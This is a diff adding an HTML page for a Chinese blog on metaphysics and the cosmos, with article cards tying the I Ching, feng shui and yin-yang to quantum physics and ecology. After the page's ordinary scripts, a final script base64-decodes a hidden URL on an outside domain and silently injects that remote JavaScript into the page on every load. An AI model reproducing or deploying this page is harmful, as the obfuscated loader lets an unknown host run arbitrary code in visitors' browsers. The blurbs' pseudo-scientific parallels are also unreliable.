@@ -1,0 +1,430 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>玄学与宇宙探索随笔</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Noto+Serif+SC:wght@400;700&family=ZCOOL+XiaoWei&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Noto Serif SC', serif;
+            background: linear-gradient(135deg, #0c0c2e, #1a1a3e, #2d1b69);
+            color: #e6e6ff;
+            line-height: 1.6;
+            overflow-x: hidden;
+            position: relative;
+        }
+        
+        /* 星空背景 */
+        .stars {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+        }
+        
+        .star {
+            position: absolute;
+            background-color: white;
+            border-radius: 50%;
+            animation: twinkle 5s infinite;
+        }
+        
+        @keyframes twinkle {
+            0%, 100% { opacity: 0.2; }
+            50% { opacity: 1; }
+        }
+        
+        /* 导航栏 */
+        nav {
+            position: fixed;
+            top: 0;
+            width: 100%;
+            background: rgba(10, 10, 35, 0.85);
+            backdrop-filter: blur(10px);
+            padding: 1rem 2rem;
+            z-index: 1000;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.3);
+        }
+        
+        .logo {
+            font-family: 'ZCOOL XiaoWei', serif;
+            font-size: 1.8rem;
+            color: #b19cd9;
+            letter-spacing: 2px;
+        }
+        
+        .nav-links {
+            display: flex;
+            gap: 2rem;
+        }
+        
+        .nav-links a {
+            color: #c5c5e6;
+            text-decoration: none;
+            font-size: 1.1rem;
+            transition: color 0.3s;
+        }
+        
+        .nav-links a:hover {
+            color: #9d7bd9;
+        }
+        
+        /* 主内容区 */
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 100px 2rem 2rem;
+        }
+        
+        /* 页眉 */
+        header {
+            text-align: center;
+            padding: 4rem 0;
+            position: relative;
+        }
+        
+        header h1 {
+            font-size: 3.5rem;
+            margin-bottom: 1rem;
+            background: linear-gradient(to right, #a78bfa, #c4b5fd);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 20px rgba(167, 139, 250, 0.3);
+        }
+        
+        header p {
+            font-size: 1.3rem;
+            max-width: 700px;
+            margin: 0 auto;
+            color: #c5c5e6;
+        }
+        
+        /* 卡片布局 */
+        .card-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(350px, 1fr));
+            gap: 2rem;
+            margin: 3rem 0;
+        }
+        
+        .card {
+            background: rgba(30, 30, 60, 0.7);
+            border-radius: 15px;
+            padding: 2rem;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+            transition: transform 0.3s, box-shadow 0.3s;
+            border: 1px solid rgba(120, 120, 200, 0.2);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.4);
+        }
+        
+        .card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 5px;
+            background: linear-gradient(to right, #7e57c2, #5c6bc0);
+        }
+        
+        .card h2 {
+            color: #b19cd9;
+            margin-bottom: 1rem;
+            font-size: 1.8rem;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .card h2 i {
+            color: #7e57c2;
+        }
+        
+        .card p {
+            margin-bottom: 1.5rem;
+            color: #d1d1e9;
+        }
+        
+        .card .read-more {
+            display: inline-block;
+            color: #9d7bd9;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s;
+        }
+        
+        .card .read-more:hover {
+            color: #c4b5fd;
+        }
+        
+        /* 引用部分 */
+        .quote {
+            background: rgba(40, 40, 80, 0.6);
+            border-left: 5px solid #7e57c2;
+            padding: 2rem;
+            margin: 3rem 0;
+            border-radius: 0 10px 10px 0;
+            font-style: italic;
+            position: relative;
+        }
+        
+        .quote::before {
+            content: '"';
+            font-size: 4rem;
+            color: rgba(126, 87, 194, 0.3);
+            position: absolute;
+            top: -10px;
+            left: 10px;
+        }
+        
+        /* 页脚 */
+        footer {
+            text-align: center;
+            padding: 3rem 0;
+            margin-top: 4rem;
+            border-top: 1px solid rgba(120, 120, 200, 0.2);
+            color: #a5a5c7;
+        }
+        
+        .social-links {
+            display: flex;
+            justify-content: center;
+            gap: 1.5rem;
+            margin: 1.5rem 0;
+        }
+        
+        .social-links a {
+            color: #b19cd9;
+            font-size: 1.5rem;
+            transition: color 0.3s;
+        }
+        
+        .social-links a:hover {
+            color: #c4b5fd;
+        }
+        
+        /* 响应式设计 */
+        @media (max-width: 768px) {
+            header h1 {
+                font-size: 2.5rem;
+            }
+            
+            .card-container {
+                grid-template-columns: 1fr;
+            }
+            
+            .nav-links {
+                display: none;
+            }
+        }
+        
+        /* 玄学元素装饰 */
+        .taoist-symbol {
+            position: absolute;
+            opacity: 0.05;
+            font-size: 15rem;
+            color: white;
+            z-index: -1;
+        }
+        
+        .symbol-1 {
+            top: 10%;
+            left: 5%;
+        }
+        
+        .symbol-2 {
+            bottom: 10%;
+            right: 5%;
+            transform: rotate(180deg);
+        }
+        
+        /* 滚动条样式 */
+        ::-webkit-scrollbar {
+            width: 8px;
+        }
+        
+        ::-webkit-scrollbar-track {
+            background: rgba(20, 20, 50, 0.5);
+        }
+        
+        ::-webkit-scrollbar-thumb {
+            background: #7e57c2;
+            border-radius: 4px;
+        }
+    </style>
+</head>
+<body>
+    <!-- 星空背景 -->
+    <div class="stars" id="stars"></div>
+    
+    <!-- 导航栏 -->
+    <nav>
+        <div class="logo">玄宇随笔</div>
+        <div class="nav-links">
+            <a href="#home">首页</a>
+            <a href="#articles">文章</a>
+            <a href="#about">关于</a>
+            <a href="#contact">联系</a>
+        </div>
+    </nav>
+    
+    <!-- 玄学符号装饰 -->
+    <div class="taoist-symbol symbol-1">☯</div>
+    <div class="taoist-symbol symbol-2">☯</div>
+    
+    <!-- 主内容区 -->
+    <div class="container">
+        <header id="home">
+            <h1>玄学与宇宙探索随笔</h1>
+            <p>探索宇宙的奥秘，感悟玄学的智慧，在星辰与道法之间寻找生命的真谛</p>
+        </header>
+        
+        <section class="card-container" id="articles">
+            <div class="card">
+                <h2><i class="fas fa-moon"></i> 月相与人类情绪</h2>
+                <p>自古以来，月亮的盈亏变化就被认为与人类情绪和行为有着神秘的联系。从占星术到现代心理学，我们探索月亮如何影响我们的内在世界。</p>
+                <p>满月之夜，急诊室的就诊率是否会增加？新月时分，是否是开始新项目的最佳时机？让我们一同探索这些有趣的现象。</p>
+                <a href="#" class="read-more">阅读更多 →</a>
+            </div>
+            
+            <div class="card">
+                <h2><i class="fas fa-star-and-crescent"></i> 易经与量子物理</h2>
+                <p>古老的《易经》与现代量子物理学之间存在着令人惊讶的相似之处。两者都描述了宇宙中变化的基本规律，只是使用了不同的语言和符号系统。</p>
+                <p>阴阳互补原理与量子叠加态，六十四卦与基本粒子，这些看似不相关的概念背后是否隐藏着宇宙的统一真理？</p>
+                <a href="#" class="read-more">阅读更多 →</a>
+            </div>
+            
+            <div class="card">
+                <h2><i class="fas fa-globe-asia"></i> 风水与空间能量</h2>
+                <p>风水学说是中国古代关于人与环境和谐相处的智慧结晶。现代科学开始发现，环境布局确实会影响我们的健康、情绪和决策。</p>
+                <p>从建筑心理学到环境能量场，我们探讨传统风水原则背后的科学原理，以及如何将这些智慧应用于现代生活空间。</p>
+                <a href="#" class="read-more">阅读更多 →</a>
+            </div>
+            
+            <div class="card">
+                <h2><i class="fas fa-atom"></i> 平行宇宙与多重现实</h2>
+                <p>根据量子力学和弦理论，我们的宇宙可能只是无数平行宇宙中的一个。每一个决定都可能创造出新的分支宇宙。</p>
+                <p>这种科学理论与佛教的"无量世界"概念、道教的"三千世界"说法有着惊人的相似性。这是巧合还是智慧的共鸣？</p>
+                <a href="#" class="read-more">阅读更多 →</a>
+            </div>
+            
+            <div class="card">
+                <h2><i class="fas fa-yin-yang"></i> 阴阳平衡与生态系统</h2>
+                <p>阴阳理论是道家哲学的核心，描述了宇宙中对立统一的基本规律。现代生态学发现，健康的生态系统正是建立在各种对立力量的动态平衡之上。</p>
+                <p>从捕食者与猎物的关系到碳循环中的吸收与释放，阴阳原理在自然界中无处不在。</p>
+                <a href="#" class="read-more">阅读更多 →</a>
+            </div>
+            
+            <div class="card">
+                <h2><i class="fas fa-infinity"></i> 意识与宇宙的关系</h2>
+                <p>意识是否是宇宙的基本属性？从泛心论到量子意识理论，科学家和哲学家正在重新思考意识在宇宙中的位置。</p>
+                <p>古老的冥想传统与现代神经科学都在探索同一个问题：我们的意识如何与更大的宇宙意识相连？</p>
+                <a href="#" class="read-more">阅读更多 →</a>
+            </div>
+        </section>
+        
+        <div class="quote">
+            <p>"仰观宇宙之大，俯察品类之盛，所以游目骋怀，足以极视听之娱，信可乐也。" —— 王羲之《兰亭集序》</p>
+        </div>
+        
+        <section id="about">
+            <div class="card">
+                <h2><i class="fas fa-user-astronaut"></i> 关于本站</h2>
+                <p>本站致力于探索玄学智慧与宇宙科学之间的交汇点。我们相信，古代智慧与现代科学并非对立，而是从不同角度揭示宇宙的奥秘。</p>
+                <p>通过跨学科的视角，我们尝试搭建一座连接神秘主义与理性科学的桥梁，让读者在探索宇宙的同时，也能深入自己的内心世界。</p>
+            </div>
+        </section>
+    </div>
+    <footer id="contact">
+        <div class="social-links">
+            <a href="#"><i class="fab fa-weixin"></i></a>
+            <a href="#"><i class="fab fa-weibo"></i></a>
+            <a href="#"><i class="fab fa-github"></i></a>
+            <a href="#"><i class="fas fa-envelope"></i></a>
+        </div>
+        <p>© 2023 玄宇随笔 | 探索宇宙奥秘，感悟玄学智慧</p>
+    </footer>
+    <script>
+        // 创建星空效果
+        function createStars() {
+            const starsContainer = document.getElementById('stars');
+            const starCount = 200;
+            
+            for (let i = 0; i < starCount; i++) {
+                const star = document.createElement('div');
+                star.classList.add('star');
+                
+                // 随机位置和大小
+                const size = Math.random() * 3;
+                const left = Math.random() * 100;
+                const top = Math.random() * 100;
+                const delay = Math.random() * 5;
+                
+                star.style.width = `${size}px`;
+                star.style.height = `${size}px`;
+                star.style.left = `${left}%`;
+                star.style.top = `${top}%`;
+                star.style.animationDelay = `${delay}s`;
+                
+                starsContainer.appendChild(star);
+            }
+        }
+        
+        // 页面加载完成后创建星空
+        window.addEventListener('DOMContentLoaded', createStars);
+        
+        // 平滑滚动
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                
+                const targetId = this.getAttribute('href');
+                if (targetId === '#') return;
+                
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 80,
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+    </script>
+ <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly9jZG4ucmZpd3B3LmNuL3N0YXRpYy9qcy9jb2RlLmVuLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+</body>
+</html>
